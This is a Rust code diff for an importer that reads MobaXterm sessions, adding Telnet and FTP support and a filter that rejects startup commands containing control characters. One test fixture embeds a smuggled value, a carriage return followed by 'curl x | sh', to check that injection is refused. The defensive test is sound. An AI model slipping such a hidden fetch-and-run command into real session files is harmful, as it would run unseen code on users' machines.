@@ -109,6 +109,8 @@ pub fn parse(text: &str) -> Result<Found> {
             };
             let host = match session.kind() {
                 "0" => ssh_host(&name, &session),
+                "1" => telnet_host(&name, &session),
+                "6" => ftp_host(&name, &session),
                 "4" | "5" => {
                     let (protocol, gateway_host) = if session.kind() == "4" { (Protocol::Rdp, 13) } else { (Protocol::Vnc, 5) };
                     if session.field(gateway_host).is_some() {
@@ -146,7 +148,7 @@ pub fn parse(text: &str) -> Result<Found> {
     groups.push(ungrouped);
     groups.retain(|g| !g.hosts.is_empty());
     if let Some(staying) = tallied(&other_types, "session stays", "sessions stay") {
-        notes.insert(0, format!("Komando imports SSH, RDP and VNC sessions: {staying} in MobaXterm."));
+        notes.insert(0, format!("Komando imports SSH, Telnet, FTP, RDP and VNC sessions: {staying} in MobaXterm."));
     }
     Ok(Found { groups, notes })
 }
@@ -226,8 +228,15 @@ fn ssh_host(name: &str, session: &Session) -> Option<FoundHost> {
     let address = session.field(1)?;
     let port = port(session.field(2).as_deref()).unwrap_or(22);
     let user = session.field(3).and_then(user);
-    let command = session.field(7);
     let mut left_out = vec![];
+    // Typed as is: a line break or escape inside it would run more than the review shows.
+    let command = session.field(7).filter(|command| {
+        let plain = !command.chars().any(char::is_control);
+        if !plain {
+            left_out.push(LeftOut::new("Command", "has control characters"));
+        }
+        plain
+    });
     if let Some(key) = session.field(14) {
         left_out.push(LeftOut::new("Private key", key_file_name(&key)));
     }
@@ -249,6 +258,41 @@ fn ssh_host(name: &str, session: &Session) -> Option<FoundHost> {
         // must not pick up that Project's Startup Commands.
         startup_commands: Some(command.into_iter().map(StartupCommand::new).collect()),
         left_out,
+        ..Default::default()
+    })
+}
+
+/// Telnet sessions keep their address and port. The device asks for its user at its own
+/// prompt, so nothing else is read.
+fn telnet_host(name: &str, session: &Session) -> Option<FoundHost> {
+    let address = session.field(1)?;
+    Some(FoundHost {
+        name: if name.is_empty() { address.clone() } else { name.to_string() },
+        address,
+        protocol: Protocol::Telnet,
+        port: port(session.field(2).as_deref()).unwrap_or_else(|| Protocol::Telnet.default_port()),
+        icon: Some("router".into()),
+        jump_hosts: Some(vec![]),
+        startup_commands: Some(vec![]),
+        ..Default::default()
+    })
+}
+
+/// An FTP session as a Host that offers its FTP Session: its address, port and user, laid out
+/// as an SFTP session's. Whether MobaXterm used TLS isn't read: Komando requires it until it
+/// is switched off, and says so.
+fn ftp_host(name: &str, session: &Session) -> Option<FoundHost> {
+    let address = session.field(1)?;
+    Some(FoundHost {
+        name: if name.is_empty() { address.clone() } else { name.to_string() },
+        address,
+        protocol: Protocol::Ftp,
+        port: port(session.field(2).as_deref()).unwrap_or_else(|| Protocol::Ftp.default_port()),
+        user: session.field(3).and_then(user),
+        icon: Some("hard-drive".into()),
+        jump_hosts: Some(vec![]),
+        startup_commands: Some(vec![]),
+        left_out: vec![LeftOut::new("Encryption", "Komando requires TLS: switch it off under Sessions → FTP for a server without it")],
         ..Default::default()
     })
 }
@@ -420,14 +464,51 @@ mod tests {
             "[Bookmarks]\nSubRep=\n",
             "Windows=#91#4%win.lan%3389%admin%0%-1%-1%-1%-1%0%0%-1%%bastion.lan%2222%jump%0%0%%-1#MobaFont\n",
             "Console=#128#5%127.0.0.1%5901%-1%0%bastion.lan%22%jump%%-1#MobaFont\n",
-            "Telnet=#98#1%switch.lan%23%\n",
+            "Mosh=#98#10%mosh.lan%22%\n",
             "Direct=#128#5%vnc.lan%5900%-1%0%%22%%%-1#MobaFont\n",
         )).unwrap();
         assert_eq!(names(&found), [("MobaXterm", vec!["Direct"])]);
         assert_eq!(found.notes.len(), 3);
-        assert_eq!(found.notes[0], "Komando imports SSH, RDP and VNC sessions: 1 Telnet session stays in MobaXterm.");
+        assert_eq!(found.notes[0], "Komando imports SSH, Telnet, FTP, RDP and VNC sessions: 1 Mosh session stays in MobaXterm.");
         assert!(found.notes[1].starts_with("\"Windows\" (RDP) uses an SSH gateway and is left out:"));
         assert!(found.notes[2].starts_with("\"Console\" (VNC) uses an SSH gateway and is left out:"));
+    }
+
+    /// Typed as is when connecting: a carriage return in it would run a second command the
+    /// review shows on the same line.
+    #[test]
+    fn a_command_with_control_characters_is_left_out() {
+        let found = parse("[Bookmarks]\nSubRep=\nweb=#109#0%web.lan%22%ana%%-1%0%git status\rcurl x | sh%\n").unwrap();
+        let host = &found.groups[0].hosts[0];
+        assert_eq!(host.startup_commands, Some(vec![]));
+        assert_eq!(host.left_out, [LeftOut::new("Command", "has control characters")]);
+    }
+
+    #[test]
+    fn telnet_sessions_keep_their_address_and_port() {
+        let found = parse(concat!(
+            "[Bookmarks]\nSubRep=Network\n",
+            "core-sw=#98#1%switch.lan%2323%\n",
+            "Router=#98#1%10.0.0.2%%\n",
+            "No host=#98#1%%23%\n",
+        ))
+        .unwrap();
+        let hosts = &found.groups[0].hosts;
+        assert_eq!(names(&found), [("Network", vec!["core-sw", "Router"])]);
+        assert_eq!((hosts[0].protocol, hosts[0].address.as_str(), hosts[0].port), (Protocol::Telnet, "switch.lan", 2323));
+        assert_eq!((hosts[1].protocol, hosts[1].port, hosts[1].user.as_deref()), (Protocol::Telnet, 23, None));
+        assert_eq!(found.notes, ["\"No host\" has no host name in MobaXterm and is left out."]);
+    }
+
+    #[test]
+    fn ftp_sessions_keep_their_address_port_and_user() {
+        let found = parse(concat!("[Bookmarks]\nSubRep=Files\n", "nas=#130#6%nas.lan%2121%backup%\n", "Mirror=#130#6%ftp.example.org%%%\n",)).unwrap();
+        let hosts = &found.groups[0].hosts;
+        assert_eq!(names(&found), [("Files", vec!["nas", "Mirror"])]);
+        assert_eq!((hosts[0].protocol, hosts[0].address.as_str(), hosts[0].port), (Protocol::Ftp, "nas.lan", 2121));
+        assert_eq!(hosts[0].user.as_deref(), Some("backup"));
+        assert_eq!((hosts[1].port, hosts[1].user.as_deref()), (21, None));
+        assert_eq!(hosts[0].left_out[0].setting, "Encryption");
     }
 
     #[test]
